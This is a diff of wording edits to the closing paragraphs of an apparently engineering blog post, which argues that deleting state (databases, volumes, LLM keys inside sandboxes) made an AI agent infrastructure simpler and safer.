-Every time I challenged one of those pieces and asked *"what if we just didn't have this?"*, the system didn't get weaker — it got **simpler, safer, cheaper, and easier to reason about**. No database to corrupt. No volumes to manage. No LLM keys inside untrusted sandboxes. And when something weird *did* happen in production (like OpenCode's retry loop), the surface area was small enough that we found the root cause and shipped a permanent fix in ten minutes.
+Every time I challenged one of those pieces and asked *"what if we just deleted this?"*, the system didn't get weaker — it got **simpler, safer, cheaper, and easier to reason about**. No database to migrate. No volumes to babysit. No LLM keys inside untrusted sandboxes. And when something unexpected *did* happen in production (like OpenCode's retry loop), the surface area was small enough that we spotted the root cause and shipped a permanent fix in ten minutes.
 
-If you're thinking about building your own agent infrastructure, start by seeing how much state you can delete. You might be surprised how little is actually left.
+If you're building agent infrastructure of your own, start by seeing how much state you can delete. You might be surprised how little is actually left.
